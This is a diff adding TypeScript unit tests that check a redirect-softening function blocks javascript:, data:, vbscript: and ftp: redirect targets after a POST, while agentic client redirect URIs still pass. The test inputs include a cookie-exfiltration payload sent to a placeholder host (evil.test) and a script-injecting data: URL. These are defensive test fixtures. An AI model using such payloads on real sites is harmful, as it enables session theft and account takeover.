@@ -113,6 +113,31 @@ describe("softenOffSiteRedirect: no cross-site 3xx answers a POST", () => {
   });
 });
 
+describe("softenOffSiteRedirect: never turns a script-capable redirect into a navigation", () => {
+  for (const [label, headers] of [["navigate", NAVIGATE], ["fetch", FETCH]] as const) {
+    for (const location of [
+      "javascript:fetch('https://evil.test/?'+document.cookie)",
+      "data:text/html,<script>alert(1)</script>",
+      "vbscript:msgbox(1)",
+      "ftp://example.test/cb",
+    ]) {
+      test(`${label}: ${location.slice(0, 12)}… → 400, no Location, URL not echoed`, async () => {
+        const res = softenOffSiteRedirect(post(headers), redirectTo(location), OWN);
+        expect(res.status).toBe(400);
+        expect(res.headers.get("location")).toBeNull();
+        expect(await res.text()).not.toContain(location.split(":")[0] + ":");
+      });
+    }
+  }
+
+  test("every agentic client redirect_uri is still navigated to", async () => {
+    for (const uri of AGENTIC_REDIRECT_URIS) {
+      const res = softenOffSiteRedirect(post(FETCH), redirectTo(`${uri}?code=c`), OWN);
+      expect(res.status).toBe(200);
+    }
+  });
+});
+
 describe("isNavigation / leavesSite", () => {
   test("Sec-Fetch-Mode decides; Accept is the fallback", () => {
     expect(isNavigation(post({ "sec-fetch-mode": "navigate" }))).toBe(true);
